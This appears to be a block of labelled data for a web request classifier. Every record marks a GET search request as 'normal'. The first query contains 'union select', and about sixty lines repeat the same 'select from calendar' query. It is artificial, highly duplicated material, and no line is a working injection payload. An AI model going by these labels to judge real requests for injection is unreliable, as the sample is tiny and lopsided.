+{"label": "normal", "request": "GET /search?q=union%20select%20notes"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
